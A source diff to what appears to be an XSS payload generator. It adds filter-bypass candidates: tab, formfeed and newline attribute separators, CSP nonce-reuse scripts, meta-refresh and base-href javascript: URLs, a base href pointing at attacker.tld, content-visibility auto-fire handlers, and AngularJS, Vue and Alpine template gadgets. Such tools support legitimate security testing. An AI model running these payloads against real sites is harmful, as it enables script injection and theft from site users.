@@ -14,12 +14,14 @@ from urllib.parse import quote as urlquote
 
 from .constants import (
     DIALOG_FUNCS,
+    FOCUSABLE_TAGS,
     GEN_EV,
     INNER_QUOTE_CTXS,
     JAVA_SPLIT_PROTOS,
     RAWTEXT_TRICK_TAGS,
     SINK_FALLBACK_FUNCS,
     TAG_HANDLERS,
+    TAG_NATIVE_ATTR_HANDLERS,
 )
 from .obfuscators import (
     _throw_forms,
@@ -27,11 +29,13 @@ from .obfuscators import (
     avail_funcs,
     bracket_funcs,
     encoded_funcs,
+    fragment_and_bridge_funcs,
     indirect_call_funcs,
     jsfuck_funcs,
     junction_ok,
     min_eff,
     noparens_funcs,
+    removed_string_pairs,
     required_ok,
     split_str,
     u6_funcs,
@@ -162,6 +166,15 @@ def _add_candidate(
         technique += " (indirect-call fn)"
     if "[][(" in payload or "(![]+[])" in payload:
         technique += " (dynamic jsfuck)"
+    if "location.hash" in payload and "url-fragment" not in technique:
+        technique += " (url-fragment # bypass)"
+    elif "atob`" in payload and "atob" not in technique:
+        technique += " (atob base64 sink)"
+    elif (
+        (payload.endswith("(name)") or "location=name" in payload)
+        and "window.name" not in technique
+    ):
+        technique += " (window.name short bridge)"
     state.out.append(
         {
             "payload": payload,
@@ -192,6 +205,60 @@ def _attr_val(state: ComposeState, fn: str) -> str:
         if q not in fn and usable(q, state.scores):
             return f"{q}{fn}{q}"
     return fn
+
+
+def _slash_q(state: ComposeState) -> str:
+    """Pick a surviving quote char for `/`-separated attribute chains.
+
+    A `/` inside an unquoted attribute value is swallowed into the value
+    (HTML5 attribute-value-unquoted state only stops at whitespace or `>`),
+    so every `name=value` that precedes a `/` separator must carry a
+    QUOTED value — `'/style=x/oncontent...'` parses `style` as one giant
+    value `x/oncontent...` while `'/style='x'/oncontent...'` yields two
+    real attributes."""
+    if usable("'", state.scores):
+        return "'"
+    if usable('"', state.scores):
+        return '"'
+    return ""
+
+
+_SEP_LABEL: dict[str, str] = {
+    "/": "slash",
+    "\t": "tab",
+    "\x0c": "formfeed",
+    "\n": "newline",
+}
+
+
+def _sep_extra(state: ComposeState, extra: str, sep: str) -> list[str]:
+    """Per-separator `extra` tokens for joined attribute lists. A `/`
+    separator needs `name=value` quoting so it is not swallowed into an
+    unquoted value; ASCII-whitespace separators terminate unquoted values
+    themselves, so tokens pass through raw (and survive quote-less filters).
+    """
+    return _slash_extra(state, extra) if sep == "/" else extra.split()
+
+
+def _slash_extra(state: ComposeState, extra: str) -> list[str]:
+    """Split a TAG_HANDLERS `extra` into `/`-separable tokens, quoting
+    `name=value` parts so the `/` separator is not swallowed into an
+    unquoted value (`type=image` -> `type='image'`). Bare names pass
+    through unchanged; when no quote survives, `name=value` degrades to
+    the bare attribute name (still parseable, possibly inert)."""
+    q = _slash_q(state)
+    out: list[str] = []
+    for p in extra.split():
+        if "=" not in p:
+            out.append(p)
+        elif q:
+            n, v = p.split("=", 1)
+            out.append(f"{n}={q}{v}{q}")
+        elif p == "src=x":
+            out.append("src")  # `<img src>` -> empty-src fetch fails -> onerror
+        else:
+            out.append(p.split("=", 1)[0])
+    return out
 
 
 def _handler_variants(state: ComposeState) -> list[tuple[str, str, str]]:
@@ -320,9 +387,19 @@ def _compose_html(state: ComposeState) -> None:
     if state.tags_ok:
         if not state.inert:
             if state.script_ok:
-                for fn in jfuncs or (
+                script_fns = jfuncs or (
                     _rebuild_fn(rsplit[0], kw, state.slash_ok) if rsplit else []
-                ):
+                )
+                if state.csp_nonce and state.space_ok:
+                    for fn in script_fns[:fn_cap]:
+                        if _shape_ok(state, "gen_script", fn):
+                            _add_candidate(
+                                state,
+                                f'<script nonce="{state.csp_nonce}" {marker}>{fn}</script>',
+                                "CSP nonce-reuse script injection",
+                                "body_direct",
+                            )
+                for fn in script_fns:
                     if _shape_ok(state, "gen_script", fn):
                         _add_candidate(
                             state,
@@ -351,6 +428,39 @@ def _compose_html(state: ComposeState) -> None:
                             "tag_removed",
                         )
 
+        if state.in_head and kw.get("javascript_proto", True) and state.space_ok:
+            for fn in jfuncs[:fn_cap]:
+                if kw.get("meta_tag", True):
+                    _add_candidate(
+                        state,
+                        f'<meta {marker} http-equiv="refresh" content="0;url=javascript:{fn}">',
+                        "head meta-refresh javascript: URL",
+                        "protocol",
+                    )
+                if kw.get("base_tag", True):
+                    _add_candidate(
+                        state,
+                        f'<base {marker} href="javascript:{fn}//">',
+                        "head base href javascript: URL",
+                        "protocol",
+                    )
+        if (
+            state.csp
+            and (
+                "'nonce-" in state.csp.lower()
+                or "'strict-dynamic'" in state.csp.lower()
+            )
+            and "base-uri" not in state.csp.lower()
+            and state.space_ok
+            and kw.get("base_tag", True)
+        ):
+            _add_candidate(
+                state,
+                f'<base {marker} href="//attacker.tld/">',
+                "CSP base-uri bypass (<base href>)",
+                "protocol",
+            )
+
         for tag, ev, extra, deps in TAG_HANDLERS:
             if all(kw.get(d, True) for d in deps) and state.space_ok:
                 for fn in hfuncs[:fn_cap]:
@@ -365,39 +475,12 @@ def _compose_html(state: ComposeState) -> None:
                         )
             elif (
                 not state.space_ok
-                and state.slash_ok
+                and state.seps
                 and kw.get(deps[0], True)
                 and kw.get(ev, True)
             ):
-                s_extras = [
-                    "src" if p == "src=x" else p for p in extra.split()
-                ]
-                for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                    parts = [
-                        f"<{tag}",
-                        *s_extras,
-                        marker,
-                        f"{ev}={fn}>",
-                    ]
-                    _add_candidate(
-                        state,
-                        "/".join(p for p in parts if p),
-                        f"slash-separated {tag} {ev} handler (space bypass)",
-                        "body_direct",
-                    )
-            else:
-                # If atoms (`<tag>` and `on*`) passed and ONLY the `pair_*`
-                # space-separated junction failed, `/` separates attributes
-                # without needing a deleted-string splitter.
-                atom_blocked = any(
-                    not kw.get(d, True)
-                    for d in deps
-                    if not d.startswith("pair_")
-                )
-                if not atom_blocked and state.slash_ok:
-                    s_extras = [
-                        "src" if p == "src=x" else p for p in extra.split()
-                    ]
+                for sep in state.seps:
+                    s_extras = _sep_extra(state, extra, sep)
                     for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
                         parts = [
                             f"<{tag}",
@@ -407,10 +490,35 @@ def _compose_html(state: ComposeState) -> None:
                         ]
                         _add_candidate(
                             state,
-                            "/".join(p for p in parts if p),
-                            f"slash-separated {tag} {ev} handler (pair-junction bypass)",
+                            sep.join(p for p in parts if p),
+                            f"{_SEP_LABEL[sep]}-separated {tag} {ev} handler (space bypass)",
                             "body_direct",
                         )
+            else:
+                # If atoms (`<tag>` and `on*`) passed and ONLY the `pair_*`
+                # space-separated junction failed, `/` separates attributes
+                # without needing a deleted-string splitter.
+                atom_blocked = any(
+                    not kw.get(d, True)
+                    for d in deps
+                    if not d.startswith("pair_")
+                )
+                if not atom_blocked and state.seps:
+                    for sep in state.seps:
+                        s_extras = _sep_extra(state, extra, sep)
+                        for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                            parts = [
+                                f"<{tag}",
+                                *s_extras,
+                                marker,
+                                f"{ev}={fn}>",
+                            ]
+                            _add_candidate(
+                                state,
+                                sep.join(p for p in parts if p),
+                                f"{_SEP_LABEL[sep]}-separated {tag} {ev} handler (pair-junction bypass)",
+                                "body_direct",
+                            )
                 for s in rsplit[:2]:
                     tag_atom = (
                         _fix_atom(state, deps[0], "<" + tag, s)
@@ -661,26 +769,25 @@ def _compose_html(state: ComposeState) -> None:
                     )
             elif (
                 not state.space_ok
-                and state.slash_ok
+                and state.seps
                 and _name_ok(deps[0])
                 and kw.get(ev, True)
             ):
-                s_extras = [
-                    "src" if p == "src=x" else p for p in extra.split()
-                ]
-                for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                    parts = [
-                        f"<{tag}",
-                        *s_extras,
-                        marker,
-                        f"{ev}={fn}//",
-                    ]
-                    _add_candidate(
-                        state,
-                        "/".join(p for p in parts if p),
-                        f"slash-separated no greater-than ({tag} {ev})",
-                        "gt_missing",
-                    )
+                for sep in state.seps:
+                    s_extras = _sep_extra(state, extra, sep)
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        parts = [
+                            f"<{tag}",
+                            *s_extras,
+                            marker,
+                            f"{ev}={fn}//",
+                        ]
+                        _add_candidate(
+                            state,
+                            sep.join(p for p in parts if p),
+                            f"{_SEP_LABEL[sep]}-separated no greater-than ({tag} {ev})",
+                            "gt_missing",
+                        )
     else:
         durl_lt = kwv.get("double_url_lt", ("", ""))[1] == "<"
         fw_lt = kwv.get("fullwidth_lt", ("", ""))[1] == "<"
@@ -724,7 +831,27 @@ def _compose_attr(state: ComposeState) -> None:
     jfuncs = state.jfuncs
     kw = state.kw
 
+    # Direct `<meta http-equiv="refresh" content="INJ">` payload (needs 0 quote
+    # or angle-bracket breakout when the reflection sits inside `content`).
+    if state.meta_refresh and kw.get("javascript_proto", True):
+        for fn in jfuncs[:fn_cap]:
+            _add_candidate(
+                state,
+                f"0;url=javascript:{fn}/*{marker}*/",
+                "meta-refresh content javascript: URL",
+                "protocol",
+            )
+
     if state.tags_ok and state.q_ok and quote:
+        if state.csp_nonce and state.script_ok and jfuncs and state.space_ok:
+            for fn in jfuncs[:fn_cap]:
+                if _shape_ok(state, "gen_script", fn):
+                    _add_candidate(
+                        state,
+                        f'{quote}><script nonce="{state.csp_nonce}" {marker}>{fn}</script>',
+                        "attribute breakout -> CSP nonce script",
+                        "breakout_tag",
+                    )
         for tag, ev, extra in _handler_variants(state):
             for fn in hfuncs[:fn_cap]:
                 if _shape_ok(state, GEN_EV.get(ev), fn) and state.space_ok:
@@ -736,25 +863,24 @@ def _compose_attr(state: ComposeState) -> None:
                         "attribute breakout -> tag",
                         "breakout_tag",
                     )
-        if not state.space_ok and state.slash_ok:
+        if not state.space_ok and state.seps:
             for tag, ev, extra, deps in TAG_HANDLERS:
                 if kw.get(deps[0], True) and kw.get(ev, True):
-                    s_extras = [
-                        "src" if p == "src=x" else p for p in extra.split()
-                    ]
-                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                        parts = [
-                            f"{quote}><{tag}",
-                            *s_extras,
-                            marker,
-                            f"{ev}={fn}>",
-                        ]
-                        _add_candidate(
-                            state,
-                            "/".join(p for p in parts if p),
-                            "slash-separated attribute breakout -> tag",
-                            "breakout_tag",
-                        )
+                    for sep in state.seps:
+                        s_extras = _sep_extra(state, extra, sep)
+                        for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                            parts = [
+                                f"{quote}><{tag}",
+                                *s_extras,
+                                marker,
+                                f"{ev}={fn}>",
+                            ]
+                            _add_candidate(
+                                state,
+                                sep.join(p for p in parts if p),
+                                f"{_SEP_LABEL[sep]}-separated attribute breakout -> tag",
+                                "breakout_tag",
+                            )
         if state.script_ok and jfuncs and state.space_ok:
             for fn in jfuncs[:fn_cap]:
                 if _shape_ok(state, "gen_script", fn):
@@ -764,21 +890,313 @@ def _compose_attr(state: ComposeState) -> None:
                         "attribute breakout -> script",
                         "breakout_tag",
                     )
+        if state.in_head and kw.get("javascript_proto", True) and state.space_ok:
+            for fn in jfuncs[:fn_cap]:
+                _add_candidate(
+                    state,
+                    f'{quote}><meta {marker} http-equiv="refresh" content="0;url=javascript:{fn}">',
+                    "attribute breakout -> meta refresh",
+                    "protocol",
+                )
+                _add_candidate(
+                    state,
+                    f'{quote}><base {marker} href="javascript:{fn}//">',
+                    "attribute breakout -> base href",
+                    "protocol",
+                )
     elif state.q_ok:
         sep = quote if quote else " "
-        if hfuncs and kw.get("autofocus", True) and kw.get("onfocus", True):
-            if state.space_ok:
-                for fn in hfuncs[:fn_cap]:
-                    if quote or " " not in fn:
+        atag = state.attr_tag.lower() if state.attr_tag else ""
+        cvis_ok = kw.get("oncontentvisibilityautostatechange", True)
+        # `/`-separated content-visibility vector — the style VALUE must be
+        # quoted or the following `/` is swallowed into the unquoted value.
+        cvis_sl = (
+            f"/style={quote}content-visibility:auto{quote}"
+            "/oncontentvisibilityautostatechange="
+        )
+
+        # 1. Hidden input (`<input type="hidden">`): plain `autofocus onfocus`
+        # never fires on a hidden input. Use `type=text` override when the
+        # reflection precedes `type="hidden"`, and always emit the zero-
+        # interaction `oncontentvisibilityautostatechange` vector (no accesskey).
+        if state.hidden_input in ("locked", "overridable") and hfuncs:
+            if (
+                state.hidden_input == "overridable"
+                and kw.get("autofocus", True)
+                and kw.get("onfocus", True)
+            ):
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} type=text autofocus onfocus={sep}{fn}"
+                                if quote
+                                else f" type=text autofocus onfocus={fn}",
+                                "hidden-input type=text override + autofocus onfocus",
+                                "attr_inject",
+                            )
+                    if quote:
+                        for fn in [
+                            f for f in hfuncs if " " not in f and quote in f
+                        ][:fn_cap]:
+                            _add_candidate(
+                                state,
+                                f"{sep} type=text autofocus onfocus={fn}//{marker}",
+                                "hidden-input type=text unquoted handler injection",
+                                "attr_inject",
+                            )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
                         _add_candidate(
                             state,
-                            f"{sep} autofocus onfocus={sep}{fn}"
-                            if quote
-                            else f" autofocus onfocus={fn} accesskey=x",
-                            "in-context attribute injection",
+                            f"{quote}/type={quote}text{quote}/autofocus/onfocus={quote}{fn}",
+                            "slash-separated hidden-input type=text override",
                             "attr_inject",
                         )
-                if quote:
+            if cvis_ok:
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} style=content-visibility:auto oncontentvisibilityautostatechange={sep}{fn}"
+                                if quote
+                                else f" style=content-visibility:auto oncontentvisibilityautostatechange={fn}",
+                                "zero-interaction hidden-input (oncontentvisibilityautostatechange)",
+                                "special_attrs",
+                            )
+                    if quote:
+                        for fn in [
+                            f for f in hfuncs if " " not in f and quote in f
+                        ][:fn_cap]:
+                            _add_candidate(
+                                state,
+                                f"{sep} style=content-visibility:auto oncontentvisibilityautostatechange={fn}//{marker}",
+                                "unquoted hidden-input (oncontentvisibilityautostatechange)",
+                                "special_attrs",
+                            )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}{cvis_sl}{quote}{fn}",
+                            "slash-separated hidden-input (oncontentvisibilityautostatechange)",
+                            "special_attrs",
+                        )
+                    for fn in [
+                        f for f in hfuncs if " " not in f and quote in f
+                    ][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}{cvis_sl}{fn}//{marker}",
+                            "slash-separated unquoted hidden-input (oncontentvisibilityautostatechange)",
+                            "special_attrs",
+                        )
+
+        # 2. `<meta>` attribute context when `<` and `>` are blocked: inject
+        # `http-equiv=refresh content=0;url=javascript:...` or display:block
+        # content-visibility auto-state handler.
+        elif atag == "meta":
+            if (
+                kw.get("javascript_proto", True)
+                and kw.get("semicolon", True)
+                and jfuncs
+            ):
+                if state.space_ok:
+                    for fn in jfuncs[:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{sep} http-equiv=refresh content={sep}0;url=javascript:{fn}"
+                            if quote
+                            else f" http-equiv=refresh content=0;url=javascript:{fn}",
+                            "meta http-equiv=refresh attribute injection",
+                            "protocol",
+                        )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in jfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}/http-equiv={quote}refresh{quote}/content={quote}0;url=javascript:{fn}",
+                            "slash-separated meta http-equiv=refresh attribute injection",
+                            "protocol",
+                        )
+            if cvis_ok and hfuncs and kw.get("semicolon", True):
+                m_cvis = (
+                    "style=display:block;content-visibility:auto "
+                    "oncontentvisibilityautostatechange="
+                )
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} {m_cvis}{sep}{fn}"
+                                if quote
+                                else f" {m_cvis}{fn}",
+                                "meta display:block + oncontentvisibilityautostatechange",
+                                "special_attrs",
+                            )
+                elif state.slash_ok and quote:
+                    m_sl = (
+                        f"style={quote}display:block;"
+                        f"content-visibility:auto{quote}/"
+                        "oncontentvisibilityautostatechange="
+                    )
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}/{m_sl}{quote}{fn}",
+                            "slash-separated meta oncontentvisibilityautostatechange",
+                            "special_attrs",
+                        )
+
+        # 3. Non-focusable HTML elements (`<div>`, `<span>`, `<p>`, `<img>`,
+        # `<body>`, `<iframe>`, ...): emit tag-native auto-fire handlers first
+        # (`onload` on body/iframe, `src=x onerror` on img/video/audio), then
+        # `tabindex=1 autofocus onfocus` + `oncontentvisibilityautostatechange`.
+        elif atag and atag not in FOCUSABLE_TAGS and hfuncs:
+            if atag in TAG_NATIVE_ATTR_HANDLERS:
+                nat_ev, nat_extra, nat_gate = TAG_NATIVE_ATTR_HANDLERS[atag]
+                if kw.get(nat_gate, True):
+                    ex_sp = f" {nat_extra}" if nat_extra else ""
+                    ex_sl = (
+                        f"/{'/'.join(_slash_extra(state, nat_extra))}"
+                        if nat_extra
+                        else ""
+                    )
+                    if state.space_ok:
+                        for fn in hfuncs[:fn_cap]:
+                            if quote or " " not in fn:
+                                _add_candidate(
+                                    state,
+                                    f"{sep}{ex_sp} {nat_ev}={sep}{fn}"
+                                    if quote
+                                    else f"{ex_sp} {nat_ev}={fn}",
+                                    f"<{atag}> native {nat_ev} attribute injection",
+                                    "attr_inject",
+                                )
+                        if quote:
+                            for fn in [
+                                f
+                                for f in hfuncs
+                                if " " not in f and quote in f
+                            ][:fn_cap]:
+                                _add_candidate(
+                                    state,
+                                    f"{sep}{ex_sp} {nat_ev}={fn}//{marker}",
+                                    f"<{atag}> unquoted {nat_ev} attribute injection",
+                                    "attr_inject",
+                                )
+                    elif state.slash_ok and quote:
+                        for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                            _add_candidate(
+                                state,
+                                f"{quote}{ex_sl}/{nat_ev}={quote}{fn}",
+                                f"slash-separated <{atag}> {nat_ev} attribute injection",
+                                "attr_inject",
+                            )
+            if (
+                kw.get("autofocus", True)
+                and kw.get("onfocus", True)
+                and kw.get("tabindex", True)
+            ):
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} tabindex=1 autofocus onfocus={sep}{fn}"
+                                if quote
+                                else f" tabindex=1 autofocus onfocus={fn}",
+                                f"non-focusable <{atag}> tabindex=1 + autofocus onfocus",
+                                "attr_inject",
+                            )
+                    if quote:
+                        for fn in [
+                            f for f in hfuncs if " " not in f and quote in f
+                        ][:fn_cap]:
+                            _add_candidate(
+                                state,
+                                f"{sep} tabindex=1 autofocus onfocus={fn}//{marker}",
+                                f"non-focusable <{atag}> unquoted tabindex=1 + onfocus",
+                                "attr_inject",
+                            )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}/tabindex={quote}1{quote}/autofocus/onfocus={quote}{fn}",
+                            f"slash-separated <{atag}> tabindex=1 + autofocus onfocus",
+                            "attr_inject",
+                        )
+                    for fn in [
+                        f for f in hfuncs if " " not in f and quote in f
+                    ][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}/tabindex={quote}1{quote}/autofocus/onfocus={fn}//{marker}",
+                            f"slash-separated unquoted <{atag}> tabindex=1 + onfocus",
+                            "attr_inject",
+                        )
+            if cvis_ok:
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} style=content-visibility:auto oncontentvisibilityautostatechange={sep}{fn}"
+                                if quote
+                                else f" style=content-visibility:auto oncontentvisibilityautostatechange={fn}",
+                                f"non-focusable <{atag}> (oncontentvisibilityautostatechange)",
+                                "special_attrs",
+                            )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}{cvis_sl}{quote}{fn}",
+                            f"slash-separated <{atag}> (oncontentvisibilityautostatechange)",
+                            "special_attrs",
+                        )
+
+        # 4. Natively focusable elements (`<input>`, `<select>`, `<textarea>`,
+        # `<button>`, `<keygen>`, or unknown `atag == ""`): preserve canonical
+        # `autofocus onfocus` emission order, plus `oncontentvisibilityautostatechange`
+        # fallback.
+        elif hfuncs:
+            if kw.get("autofocus", True) and kw.get("onfocus", True):
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} autofocus onfocus={sep}{fn}"
+                                if quote
+                                else f" autofocus onfocus={fn}",
+                                "in-context attribute injection",
+                                "attr_inject",
+                            )
+                    if quote:
+                        for fn in [
+                            f
+                            for f in hfuncs
+                            if " " not in f and quote in f
+                        ][:fn_cap]:
+                            _add_candidate(
+                                state,
+                                f"{sep} autofocus onfocus={fn}//{marker}",
+                                "unquoted handler injection (inner-quote bypass)",
+                                "attr_inject",
+                            )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}/autofocus/onfocus={quote}{fn}",
+                            "slash-separated attribute injection (space bypass)",
+                            "attr_inject",
+                        )
                     for fn in [
                         f
                         for f in hfuncs
@@ -786,29 +1204,30 @@ def _compose_attr(state: ComposeState) -> None:
                     ][:fn_cap]:
                         _add_candidate(
                             state,
-                            f"{sep} autofocus onfocus={fn}//{marker}",
-                            "unquoted handler injection (inner-quote bypass)",
+                            f"{quote}/autofocus/onfocus={fn}//{marker}",
+                            "slash-separated unquoted handler injection (inner-quote bypass)",
                             "attr_inject",
                         )
-            elif state.slash_ok and quote:
-                for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
-                    _add_candidate(
-                        state,
-                        f"{quote}/autofocus/onfocus={quote}{fn}",
-                        "slash-separated attribute injection (space bypass)",
-                        "attr_inject",
-                    )
-                for fn in [
-                    f
-                    for f in hfuncs
-                    if " " not in f and quote in f
-                ][:fn_cap]:
-                    _add_candidate(
-                        state,
-                        f"{quote}/autofocus/onfocus={fn}//{marker}",
-                        "slash-separated unquoted handler injection (inner-quote bypass)",
-                        "attr_inject",
-                    )
+            if cvis_ok:
+                if state.space_ok:
+                    for fn in hfuncs[:fn_cap]:
+                        if quote or " " not in fn:
+                            _add_candidate(
+                                state,
+                                f"{sep} style=content-visibility:auto oncontentvisibilityautostatechange={sep}{fn}"
+                                if quote
+                                else f" style=content-visibility:auto oncontentvisibilityautostatechange={fn}",
+                                "in-context attribute injection (oncontentvisibilityautostatechange)",
+                                "special_attrs",
+                            )
+                elif state.slash_ok and quote:
+                    for fn in [f for f in hfuncs if " " not in f][:fn_cap]:
+                        _add_candidate(
+                            state,
+                            f"{quote}{cvis_sl}{quote}{fn}",
+                            "slash-separated attribute injection (oncontentvisibilityautostatechange)",
+                            "special_attrs",
+                        )
 
     # Validated-format family (FILTER_VALIDATE_EMAIL): `"<inject>"@x.y` is a
     # legal RFC 5321 quoted-local-part address — the `"` pair both breaks out
@@ -824,13 +1243,16 @@ def _compose_attr(state: ComposeState) -> None:
         and state.kw.get("email_form", True)
     ):
         email_fns = [
-            f for f in hfuncs if '"' not in f and " " not in f
+            f
+            for f in hfuncs
+            if '"' not in f and "'" not in f and " " not in f
         ]
         if state.slash_ok:
+            sq = "'"
             for fn in email_fns[:fn_cap]:
                 _add_candidate(
                     state,
-                    f'"/autofocus/onfocus={fn}"@x.y',
+                    f'"/autofocus/onfocus={sq}{fn}{sq}"@x.y',
                     "email-format attribute injection (quoted local-part)",
                     "attr_inject",
                 )
@@ -867,10 +1289,10 @@ def _compose_attr(state: ComposeState) -> None:
                         f"word-vocabulary attribute injection ({ev})",
                         "attr_inject",
                     )
-                elif state.slash_ok and quote:
+                elif state.slash_ok and quote and quote not in fn:
                     _add_candidate(
                         state,
-                        f"{quote}/{ev}={fn}/x={quote}",
+                        f"{quote}/{ev}={quote}{fn}{quote}/x={quote}",
                         f"slash-separated word-vocabulary attribute injection ({ev})",
                         "attr_inject",
                     )
@@ -1430,14 +1852,15 @@ def _compose_comment(state: ComposeState) -> None:
                         "comment breakout",
                         "comment_break",
                     )
-        elif (not state.space_ok or not kw.get("pair_svg_onload", True)) and state.slash_ok:
-            for fn in [f for f in state.hfuncs if " " not in f][:fn_cap]:
-                _add_candidate(
-                    state,
-                    f"--><svg/{marker}/onload={fn}>",
-                    "slash-separated comment breakout (space bypass)",
-                    "comment_break",
-                )
+        elif (not state.space_ok or not kw.get("pair_svg_onload", True)) and state.seps:
+            for sep in state.seps:
+                for fn in [f for f in state.hfuncs if " " not in f][:fn_cap]:
+                    _add_candidate(
+                        state,
+                        sep.join(["--><svg", marker, f"onload={fn}>"]),
+                        f"{_SEP_LABEL[sep]}-separated comment breakout (space bypass)",
+                        "comment_break",
+                    )
 
 
 _CONTEXT_STRATEGIES: dict[str, Callable[[ComposeState], None]] = {
@@ -1453,6 +1876,67 @@ _CONTEXT_STRATEGIES: dict[str, Callable[[ComposeState], None]] = {
     "js_string": _compose_js_string,
     "comment": _compose_comment,
 }
+
+
+def _compose_csp_framework_gadgets(state: ComposeState) -> None:
+    """Strictly isolated CSP `unsafe-eval` + client-side framework CSTI gadgets.
+    Emitted ONLY when `state.frameworks` is non-empty OR `state.csp` explicitly
+    allows `'unsafe-eval'` while blocking `'unsafe-inline'`, and appended after
+    all general candidates so it never interferes with standard payloads."""
+    csp_low = state.csp.lower()
+    unsafe_eval_csp = (
+        "'unsafe-eval'" in csp_low and "'unsafe-inline'" not in csp_low
+    )
+    if not state.frameworks and not unsafe_eval_csp:
+        return
+    marker = state.marker
+    fws = set(state.frameworks) or {"angular", "vue", "alpine"}
+
+    if state.ctx == "html":
+        if "angular" in fws and state.kw.get("braces", True):
+            if state.tags_ok and state.space_ok:
+                _add_candidate(
+                    state,
+                    f"<div ng-app {marker}>{{{{$on.constructor('alert(1)')()}}}}</div>",
+                    "CSP unsafe-eval AngularJS ng-app CSTI gadget",
+                    "obfuscation",
+                )
+            _add_candidate(
+                state,
+                f"{{{{constructor.constructor('alert(1)')()}}}}<!--{marker}-->",
+                "CSP unsafe-eval AngularJS template expression gadget",
+                "obfuscation",
+            )
+        if "alpine" in fws and state.tags_ok and state.space_ok:
+            _add_candidate(
+                state,
+                f'<div {marker} x-data x-init="alert(1)"></div>',
+                "CSP unsafe-eval Alpine.js x-init gadget",
+                "obfuscation",
+            )
+        if "vue" in fws and state.kw.get("braces", True):
+            _add_candidate(
+                state,
+                f"{{{{_openBlock.constructor('alert(1)')()}}}}<!--{marker}-->",
+                "CSP unsafe-eval Vue template expression gadget",
+                "obfuscation",
+            )
+    elif state.ctx == "attr" and state.q_ok and state.quote and state.space_ok:
+        q = state.quote
+        if "angular" in fws:
+            _add_candidate(
+                state,
+                f"{q} ng-app ng-init={q}$on.constructor('alert(1)')()",
+                "CSP unsafe-eval AngularJS attribute gadget",
+                "obfuscation",
+            )
+        if "alpine" in fws:
+            _add_candidate(
+                state,
+                f"{q} x-data x-init={q}alert(1)",
+                "CSP unsafe-eval Alpine.js attribute gadget",
+                "obfuscation",
+            )
 
 
 def compose(
@@ -1472,6 +1956,15 @@ def compose(
     dom_url_sink: bool = False,
     hoist_names: tuple[str, ...] | list[str] | None = None,
     fmt_gate: str = "",
+    attr_tag: str = "",
+    hidden_input: str = "",
+    meta_refresh: bool = False,
+    in_head: bool = False,
+    max_len: int | None = None,
+    csp: str = "",
+    csp_nonce: str = "",
+    csp_rel_script: bool = False,
+    frameworks: tuple[str, ...] | list[str] | None = None,
 ) -> list[dict[str, Any]]:
     """Assemble candidate payloads from grammar primitives for a reflection context."""
     kw_dict = kw or {}
@@ -1495,6 +1988,15 @@ def compose(
         dom_url_sink=dom_url_sink,
         hoist_names=tuple(hoist_names or ()),
         fmt_gate=fmt_gate,
+        attr_tag=attr_tag,
+        hidden_input=hidden_input,
+        meta_refresh=meta_refresh,
+        in_head=in_head,
+        max_len=max_len,
+        csp=csp,
+        csp_nonce=csp_nonce,
+        csp_rel_script=csp_rel_script,
+        frameworks=tuple(frameworks or ()),
     )
 
     state.tags_ok = usable("<", scores) and usable(">", scores)
@@ -1502,6 +2004,14 @@ def compose(
     state.space_ok = (kw_dict.get("space") is not False) or bool(
         kw_dict.get("pair_img_onerror")
     )
+    # Mutation separators: "/" needs its char probe; TAB/FF/LF need their
+    # keyword probes. Emitted only where the space form is unavailable —
+    # wave-2 alternates over junctions whose space shape was signatured.
+    state.seps = (["/"] if state.slash_ok else []) + [
+        s
+        for s, k in (("\t", "tab_sep"), ("\x0c", "ff_sep"), ("\n", "newline"))
+        if kw_dict.get(k)
+    ]
     state.q_ok = quote == "" or usable(quote, scores)
     state.script_ok = kw_dict.get("script_tag", True)
 
@@ -1515,11 +2025,7 @@ def compose(
     )
 
     splitters = sorted(
-        (
-            (n, e)
-            for n, (e, g) in kwv_dict.items()
-            if not kw_dict.get(n, True) and e and g == ""
-        ),
+        removed_string_pairs(kw_dict, kwv_dict),
         key=lambda p: (p[0] != "rand_tag", "<" not in p[1], p[0]),
     )
     state.rsplit = [s for _, s in splitters]
@@ -1532,6 +2038,16 @@ def compose(
         or not kw_dict.get("call_alert", True)
         or not kw_dict.get("gen_call", True)
     )
+    short_cap = max_len is not None and max_len <= 60
+    fb_list = (
+        [
+            f
+            for f in fragment_and_bridge_funcs(kw_dict, max_len=max_len)
